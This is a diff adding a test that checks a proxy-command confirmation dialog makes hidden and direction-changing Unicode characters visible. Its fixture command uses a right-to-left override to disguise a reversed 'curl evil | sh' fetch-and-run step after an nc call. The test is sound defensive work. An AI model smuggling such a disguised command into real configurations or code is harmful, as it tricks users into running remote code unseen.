@@ -61,4 +61,22 @@ describe("ProxyCommandDialog", () => {
     await act(async () => button("Cancel")?.click());
     expect(resolve).toHaveBeenCalledWith(false);
   });
+
+  it("makes hidden and direction-changing characters visible", async () => {
+    useProxyCommandAsks.setState({
+      queue: [
+        {
+          host: "db",
+          proxy: "p",
+          command: "nc %h %p\u202e;hs|live lruc\u200b",
+          resolve: vi.fn(),
+        },
+      ],
+    });
+    root = createRoot(document.body.appendChild(document.createElement("div")));
+    await act(async () => root?.render(<ProxyCommandDialog />));
+    expect(document.querySelector("pre")?.textContent).toBe(
+      "nc %h %p<U+202E>;hs|live lruc<U+200B>",
+    );
+  });
 });
